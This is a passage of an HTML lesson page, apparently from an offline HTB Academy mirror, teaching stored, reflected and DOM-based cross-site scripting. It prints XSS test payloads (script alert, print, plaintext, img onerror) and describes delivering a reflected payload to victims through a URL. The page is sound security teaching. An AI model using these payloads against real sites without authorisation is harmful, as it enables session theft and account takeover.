@@ -1,0 +1,661 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Cross-Site Scripting (XSS) · HTB Academy Library</title>
+<meta name="description" content="As web applications become more advanced and more common, so do web application vulnerabilities. Among the most common types of web application vulnerabilities are Cross Site Scripting (XSS) vulnerabilities. XSS…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Cross-Site Scripting (XSS)</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Cross-Site Scripting (XSS)</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=penetration-tester">Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=web-penetration-tester">Web Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a></div>
+    <h1>Cross-Site Scripting (XSS)</h1>
+    <p class="module-summary">As web applications become more advanced and more common, so do web application vulnerabilities. Among the most common types of web application vulnerabilities are Cross Site Scripting (XSS) vulnerabilities. XSS…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>10 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±42 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>27 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>9.255 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="cross-site-scripting-xss" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/cross-site-scripting-xss.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>As web applications become more advanced and more common, so do web application vulnerabilities. Among the most common types of web application vulnerabilities are <a href="https://owasp.org/www-community/attacks/xss/" target="_blank" rel="noopener noreferrer">Cross-Site Scripting (XSS)</a> vulnerabilities. XSS vulnerabilities take advantage of a flaw in user input sanitization to "write" JavaScript code to the page and execute it on the client side, leading to several types of attacks.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">What is XSS</h2>
+<p>A typical web application works by receiving the HTML code from the back-end server and rendering it on the client-side internet browser. When a vulnerable web application does not properly sanitize user input, a malicious user can inject extra JavaScript code in an input field (e.g., comment/reply), so once another user views the same page, they unknowingly execute the malicious JavaScript code.</p>
+<p>XSS vulnerabilities are solely executed on the client-side and hence do not directly affect the back-end server. They can only affect the user executing the vulnerability. The direct impact of XSS vulnerabilities on the back-end server may be relatively low, but they are very commonly found in web applications, so this equates to a medium risk (<code>low impact + high probability = medium risk</code>), which we should always attempt to <code>reduce</code> risk by detecting, remediating, and proactively preventing these types of vulnerabilities.</p>
+<p><img class="md-image" src="../../assets/media/4d/4d8e1fddb2461290.webp" alt="Risk matrix with axes: Probability (low to high) and Impact (low to high), showing strategies: Reduce, Avoid, Accept, Transfer." width="1600" height="1021" loading="lazy" decoding="async" data-full="../../assets/media/4d/4d8e1fddb2461290.webp" data-caption="Risk matrix with axes: Probability (low to high) and Impact (low to high), showing strategies: Reduce, Avoid, Accept, Transfer."></p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">XSS Attacks</h2>
+<p>XSS vulnerabilities can facilitate a wide range of attacks, which can be anything that can be executed through browser JavaScript code. A basic example of an XSS attack is having the target user unwittingly send their session cookie to the attacker's web server. Another example is having the target's browser execute API calls that lead to a malicious action, like changing the user's password to a password of the attacker's choosing. There are many other types of XSS attacks, from Bitcoin mining to displaying ads.</p>
+<p>As XSS attacks execute JavaScript code within the browser, they are limited to the browser's JS engine (i.e., V8 in Chrome). They cannot execute system-wide JavaScript code to do something like system-level code execution. In modern browsers, they are also limited to the same domain of the vulnerable website. Nevertheless, being able to execute JavaScript in a user's browser may still lead to a wide variety of attacks, as mentioned above. In addition to this, if a skilled researcher identifies a binary vulnerability in a web browser (e.g., a Heap overflow in Chrome), they can utilize an XSS vulnerability to execute a JavaScript exploit on the target's browser, which eventually breaks out of the browser's sandbox and executes code on the user's machine.</p>
+<p>XSS vulnerabilities may be found in almost all modern web applications and have been actively exploited for the past two decades. A well-known XSS example is the <a href="https://en.wikipedia.org/wiki/Samy_(computer_worm)" target="_blank" rel="noopener noreferrer">Samy Worm</a>, which was a browser-based worm that exploited a stored XSS vulnerability in the social networking website MySpace back in 2005. It executed when viewing an infected webpage by posting a message on the victim's MySpace page that read, "Samy is my hero." The message itself also contained the same JavaScript payload to re-post the same message when viewed by others. Within a single day, more than a million MySpace users had this message posted on their pages. Even though this specific payload did not do any actual harm, the vulnerability could have been utilized for much more nefarious purposes, like stealing users' credit card information, installing key loggers on their browsers, or even exploiting a binary vulnerability in user's web browsers (which was more common in web browsers back then).</p>
+<p>In 2014, a security researcher accidentally identified an <a href="https://blog.sucuri.net/2014/06/serious-cross-site-scripting-vulnerability-in-tweetdeck-twitter.html" target="_blank" rel="noopener noreferrer">XSS vulnerability</a> in Twitter's TweetDeck dashboard. This vulnerability was exploited to create a <a href="https://twitter.com/derGeruhn/status/476764918763749376" target="_blank" rel="noopener noreferrer">self-retweeting tweet</a> in Twitter, which led the tweet to be retweeted more than 38,000 times in under two minutes. Eventually, it forced Twitter to <a href="https://www.theguardian.com/technology/2014/jun/11/twitter-tweetdeck-xss-flaw-users-vulnerable" target="_blank" rel="noopener noreferrer">temporarily shut down TweetDeck</a> while they patched the vulnerability.</p>
+<p>To this day, even the most prominent web applications have XSS vulnerabilities that can be exploited. Even Google's search engine page had multiple XSS vulnerabilities in its search bar, the most recent of which was in <a href="https://www.acunetix.com/blog/web-security-zone/mutation-xss-in-google-search/" target="_blank" rel="noopener noreferrer">2019</a> when an XSS vulnerability was found in the XML library. Furthermore, the Apache Server, the most commonly used web server on the internet, once reported an <a href="https://blogs.apache.org/infra/entry/apache_org_04_09_2010" target="_blank" rel="noopener noreferrer">XSS Vulnerability</a> that was being actively exploited to steal user passwords of certain companies. All of this tells us that XSS vulnerabilities should be taken seriously, and a good amount of effort should be put towards detecting and preventing them.</p>
+<hr>
+<h2 id="section-1-h2-3" class="anchored">Types of XSS</h2>
+<p>There are three main types of XSS vulnerabilities:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Type</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Stored (Persistent) XSS</code></td>
+<td>The most critical type of XSS, which occurs when user input is stored on the back-end database and then displayed upon retrieval (e.g., posts or comments)</td>
+</tr>
+<tr>
+<td><code>Reflected (Non-Persistent) XSS</code></td>
+<td>Occurs when user input is displayed on the page after being processed by the backend server, but without being stored (e.g., search result or error message)</td>
+</tr>
+<tr>
+<td><code>DOM-based XSS</code></td>
+<td>Another Non-Persistent XSS type that occurs when user input is directly shown in the browser and is completely processed on the client-side, without reaching the back-end server (e.g., through client-side HTTP parameters or anchor tags)</td>
+</tr>
+</tbody>
+</table></div><p>We will cover each of these types in the upcoming sections and work through exercises to see how each of them occurs, and then we will also see how each of them can be utilized in attacks.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Stored XSS<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Before we learn how to discover XSS vulnerabilities and utilize them for various attacks, we must first understand the different types of XSS vulnerabilities and their differences to know which to use in each kind of attack.</p>
+<p>The first and most critical type of XSS vulnerability is <code>Stored XSS</code> or <code>Persistent XSS</code>. If our injected XSS payload gets stored in the back-end database and retrieved upon visiting the page, this means that our XSS attack is persistent and may affect any user that visits the page.</p>
+<p>This makes this type of XSS the most critical, as it affects a much wider audience since any user who visits the page would be a victim of this attack. Furthermore, Stored XSS may not be easily removable, and the payload may need removing from the back-end database.</p>
+<p>We can start the server below to view and practice a Stored XSS example. As we can see, the web page is a simple <code>To-Do List</code> app that we can add items to. We can try typing <code>test</code> and hitting enter/return to add a new item and see how the page handles it:
+<img class="md-image" src="../../assets/media/95/95916125e665e898.webp" alt="To-Do List interface with task input field and reset button." width="1234" height="348" loading="lazy" decoding="async" data-full="../../assets/media/95/95916125e665e898.webp" data-caption="To-Do List interface with task input field and reset button."></p>
+<p>As we can see, our input was displayed on the page. If no sanitization or filtering was applied to our input, the page might be vulnerable to XSS.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">XSS Testing Payloads</h2>
+<p>We can test whether the page is vulnerable to XSS with the following basic XSS payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-title function_">alert</span>(<span class="hljs-variable language_">window</span>.<span class="hljs-property">origin</span>)</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>We use this payload as it is a very easy-to-spot method to know when our XSS payload has been successfully executed. Suppose the page allows any input and does not perform any sanitization on it. In that case, the alert should pop up with the URL of the page it is being executed on, directly after we input our payload or when we refresh the page:</p>
+<p><img class="md-image" src="../../assets/media/ac/ac38f57412467ca2.webp" alt="IP address 139.59.166.56:31323 with OK button." width="372" height="124" loading="lazy" decoding="async" data-full="../../assets/media/ac/ac38f57412467ca2.webp" data-caption="IP address 139.59.166.56:31323 with OK button."></p>
+<p>As we can see, we did indeed get the alert, which means that the page is vulnerable to XSS, since our payload executed successfully. We can confirm this further by looking at the page source by clicking [<code>CTRL+U</code>] or right-clicking and selecting <code>View Page Source</code>, and we should see our payload in the page source:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"list-unstyled"</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"todo"</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-title function_">alert</span>(<span class="hljs-variable language_">window</span>.<span class="hljs-property">origin</span>)</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> Many modern web applications utilize cross-domain IFrames to handle user input, so that even if the web form is vulnerable to XSS, it would not be a vulnerability on the main web application. This is why we are showing the value of <code>window.origin</code> in the alert box, instead of a static value like <code>1</code>. In this case, the alert box would reveal the URL it is being executed on, and will confirm which form is the vulnerable one, in case an IFrame was being used.</p>
+    </div>
+</div>
+<p>As some modern browsers may block the <code>alert()</code> JavaScript function in specific locations, it may be handy to know a few other basic XSS payloads to verify the existence of XSS. One such XSS payload is <code>&lt;plaintext&gt;</code>, which will stop rendering the HTML code that comes after it and display it as plaintext. Another easy-to-spot payload is <code>&lt;script&gt;print()&lt;/script&gt;</code> that will pop up the browser print dialog, which is unlikely to be blocked by any browsers. Try using these payloads to see how each works. You may use the reset button to remove any current payloads.</p>
+
+<p>To see whether the payload is persistent and stored on the back-end, we can refresh the page and see whether we get the alert again. If we do, we would see that we keep getting the alert even throughout page refreshes, confirming that this is indeed a <code>Stored/Persistent XSS</code> vulnerability. This is not unique to us, as any user who visits the page will trigger the XSS payload and get the same alert.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Reflected XSS<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are two types of <code>Non-Persistent XSS</code> vulnerabilities: <code>Reflected XSS</code>, which gets processed by the back-end server, and <code>DOM-based XSS</code>, which is completely processed on the client-side and never reaches the back-end server. Unlike Persistent XSS, <code>Non-Persistent XSS</code> vulnerabilities are temporary and are not persistent through page refreshes. Hence, our attacks only affect the targeted user and will not affect other users who visit the page.</p>
+<p><code>Reflected XSS</code> vulnerabilities occur when our input reaches the back-end server and gets returned to us without being filtered or sanitized. There are many cases in which our entire input might get returned to us, like error messages or confirmation messages. In these cases, we may attempt using XSS payloads to see whether they execute. However, as these are usually temporary messages, once we move from the page, they would not execute again, and hence they are <code>Non-Persistent</code>.</p>
+<p>We can start the server below to practice on a web page vulnerable to a Reflected XSS vulnerability. It is a similar <code>To-Do List</code> app to the one we practiced with in the previous section. We can try adding any <code>test</code> string to see how it's handled:</p>
+<p><img class="md-image" src="../../assets/media/92/9212b140d7b440aa.webp" alt="To-Do List interface with a text input labeled 'Your Task' and an 'Add' button. Error message: 'Task 'test' could not be added.'" width="1600" height="394" loading="lazy" decoding="async" data-full="../../assets/media/92/9212b140d7b440aa.webp" data-caption="To-Do List interface with a text input labeled 'Your Task' and an 'Add' button. Error message: 'Task 'test' could not be added.'"></p>
+<p>As we can see, we get <code>Task 'test' could not be added.</code>, which includes our input <code>test</code> as part of the error message. If our input was not filtered or sanitized, the page might be vulnerable to XSS. We can try the same XSS payload we used in the previous section and click <code>Add</code>:</p>
+<p><img class="md-image" src="../../assets/media/c5/c57966b0c47bc37f.webp" alt="To-Do List input with script tag 'alert(window.origin)</script>' and 'Add' button." width="951" height="265" loading="lazy" decoding="async" data-full="../../assets/media/c5/c57966b0c47bc37f.webp" data-caption="To-Do List input with script tag 'alert(window.origin)</script>' and 'Add' button."></p>
+<p>Once we click <code>Add</code>, we get the alert pop-up:</p>
+<p><img class="md-image" src="../../assets/media/ac/ac38f57412467ca2.webp" alt="IP address 139.59.166.56:31323 with 'OK' button." width="372" height="124" loading="lazy" decoding="async" data-full="../../assets/media/ac/ac38f57412467ca2.webp" data-caption="IP address 139.59.166.56:31323 with 'OK' button."></p>
+<p>In this case, we see that the error message now says <code>Task '' could not be added.</code>. Since our payload is wrapped with a <code>&lt;script&gt;</code> tag, it does not get rendered by the browser, so we get empty single quotes <code>''</code> instead. We can once again view the page source to confirm that the error message includes our XSS payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">ul</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"list-unstyled"</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"todo"</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">div</span> <span class="hljs-attr">style</span>=<span class="hljs-string">"padding-left:25px"</span>&gt;</span>Task '<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-title function_">alert</span>(<span class="hljs-variable language_">window</span>.<span class="hljs-property">origin</span>)</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>' could not be added.<span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">ul</span>&gt;</span>
+</code></pre></div><p>As we can see, the single quotes indeed contain our XSS payload <code>'&lt;script&gt;alert(window.origin)&lt;/script&gt;'</code>.</p>
+<p>If we visit the <code>Reflected</code> page again, the error message no longer appears, and our XSS payload is not executed, which means that this XSS vulnerability is indeed <code>Non-Persistent</code>.</p>
+<p><code>But if the XSS vulnerability is Non-Persistent, how would we target victims with it?</code></p>
+<p>This depends on which HTTP request is used to send our input to the server. We can check this through the Firefox <code>Developer Tools</code> by clicking [<code>CTRL+Shift+I</code>] and selecting the <code>Network</code> tab. Then, we can put our <code>test</code> payload again and click <code>Add</code> to send it:</p>
+<p><img class="md-image" src="../../assets/media/f9/f948dfbe932ec61b.webp" alt="Network tab showing HTTP requests: 200 status for localhost index.php, bootstrap.min.js, jquery.min.js; 404 status for localhost favicon.ico." width="1379" height="372" loading="lazy" decoding="async" data-full="../../assets/media/f9/f948dfbe932ec61b.webp" data-caption="Network tab showing HTTP requests: 200 status for localhost index.php, bootstrap.min.js, jquery.min.js; 404 status for localhost favicon.ico."></p>
+<p>As we can see, the first row shows that our request was a <code>GET</code> request. <code>GET</code> request sends their parameters and data as part of the URL. So, <code>to target a user, we can send them a URL containing our payload</code>. To get the URL, we can copy the URL from the URL bar in Firefox after sending our XSS payload, or we can right-click on the <code>GET</code> request in the <code>Network</code> tab and select <code>Copy&gt;Copy URL</code>. Once the victim visits this URL, the XSS payload would execute:</p>
+<p><img class="md-image" src="../../assets/media/ac/ac38f57412467ca2.webp" alt="IP address 139.59.166.56:31323 with 'OK' button." width="372" height="124" loading="lazy" decoding="async" data-full="../../assets/media/ac/ac38f57412467ca2.webp" data-caption="IP address 139.59.166.56:31323 with 'OK' button."></p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>DOM XSS<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The third and final type of XSS is another <code>Non-Persistent</code> type called <code>DOM-based XSS</code>. While <code>reflected XSS</code> sends the input data to the back-end server through HTTP requests, DOM XSS is completely processed on the client-side through JavaScript. DOM XSS occurs when JavaScript is used to change the page source through the <code>Document Object Model (DOM)</code>.</p>
+<p>We can run the server below to see an example of a web application vulnerable to DOM XSS. We can try adding a <code>test</code> item, and we see that the web application is similar to the <code>To-Do List</code> web applications we previously used:</p>
+<p><img class="md-image" src="../../assets/media/62/62dfd4a540e8bd51.webp" alt="To-Do List with input 'test' and 'Add' button. Next Task: test." width="1226" height="336" loading="lazy" decoding="async" data-full="../../assets/media/62/62dfd4a540e8bd51.webp" data-caption="To-Do List with input 'test' and 'Add' button. Next Task: test."></p>
+<p>However, if we open the <code>Network</code> tab in the Firefox Developer Tools, and re-add the <code>test</code> item, we would notice that no HTTP requests are being made:</p>
+<p><img class="md-image" src="../../assets/media/24/244d3441cfbd6297.webp" alt="Network tab instructions: Reload for network activity, click stopwatch for performance analysis." width="1216" height="310" loading="lazy" decoding="async" data-full="../../assets/media/24/244d3441cfbd6297.webp" data-caption="Network tab instructions: Reload for network activity, click stopwatch for performance analysis."></p>
+<p>We see that the input parameter in the URL is using a hashtag <code>#</code> for the item we added, which means that this is a client-side parameter that is completely processed on the browser. This indicates that the input is being processed at the client-side through JavaScript and never reaches the back-end; hence it is a <code>DOM-based XSS</code>.</p>
+<p>Furthermore, if we look at the page source by hitting [<code>CTRL+U</code>], we will notice that our <code>test</code> string is nowhere to be found. This is because the JavaScript code is updating the page when we click the <code>Add</code> button, which is after the page source is retrieved by our browser, hence the base page source will not show our input, and if we refresh the page, it will not be retained (i.e. <code>Non-Persistent</code>). We can still view the rendered page source with the Web Inspector tool by clicking [<code>CTRL+SHIFT+C</code>]:
+<img class="md-image" src="../../assets/media/26/269804ce20fa359b.webp" alt="HTML inspector showing links to Bootstrap and jQuery, with 'Next Task: test' in a list." width="1386" height="538" loading="lazy" decoding="async" data-full="../../assets/media/26/269804ce20fa359b.webp" data-caption="HTML inspector showing links to Bootstrap and jQuery, with 'Next Task: test' in a list."></p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Source &amp; Sink</h2>
+<p>To further understand the nature of the DOM-based XSS vulnerability, we must understand the concept of the <code>Source</code> and <code>Sink</code> of the object displayed on the page. The <code>Source</code> is the JavaScript object that takes the user input, and it can be any input parameter like a URL parameter or an input field, as we saw above.</p>
+<p>On the other hand, the <code>Sink</code> is the function that writes the user input to a DOM Object on the page. If the <code>Sink</code> function does not properly sanitize the user input, it would be vulnerable to an XSS attack. Some of the commonly used JavaScript functions to write to DOM objects are:</p>
+<ul>
+<li><code>document.write()</code></li>
+<li><code>DOM.innerHTML</code></li>
+<li><code>DOM.outerHTML</code></li>
+</ul>
+<p>Furthermore, some of the <code>jQuery</code> library functions that write to DOM objects are:</p>
+<ul>
+<li><code>add()</code></li>
+<li><code>after()</code></li>
+<li><code>append()</code></li>
+</ul>
+<p>If a <code>Sink</code> function writes the exact input without any sanitization (like the above functions), and no other means of sanitization were used, then we know that the page should be vulnerable to XSS.</p>
+<p>We can look at the source code of the <code>To-Do</code> web application, and check <code>script.js</code>, and we will see that the <code>Source</code> is being taken from the <code>task=</code> parameter:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> pos = <span class="hljs-variable language_">document</span>.<span class="hljs-property">URL</span>.<span class="hljs-title function_">indexOf</span>(<span class="hljs-string">"task="</span>);
+<span class="hljs-keyword">var</span> task = <span class="hljs-variable language_">document</span>.<span class="hljs-property">URL</span>.<span class="hljs-title function_">substring</span>(pos + <span class="hljs-number">5</span>, <span class="hljs-variable language_">document</span>.<span class="hljs-property">URL</span>.<span class="hljs-property">length</span>);
+</code></pre></div><p>Right below these lines, we see that the page uses the <code>innerHTML</code> function to write the <code>task</code> variable in the <code>todo</code> DOM:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"todo"</span>).<span class="hljs-property">innerHTML</span> = <span class="hljs-string">"&lt;b&gt;Next Task:&lt;/b&gt; "</span> + <span class="hljs-built_in">decodeURIComponent</span>(task);
+</code></pre></div><p>So, we can see that we can control the input, and the output is not being sanitized, so this page should be vulnerable to DOM XSS.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">DOM Attacks</h2>
+<p>If we try the XSS payload we have been using previously, we will see that it will not execute. This is because the <code>innerHTML</code> function does not allow the use of the <code>&lt;script&gt;</code> tags within it as a security feature. Still, there are many other XSS payloads we use that do not contain <code>&lt;script&gt;</code> tags, like the following XSS payload:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">""</span> <span class="hljs-attr">onerror</span>=<span class="hljs-string">alert(window.origin)</span>&gt;</span>
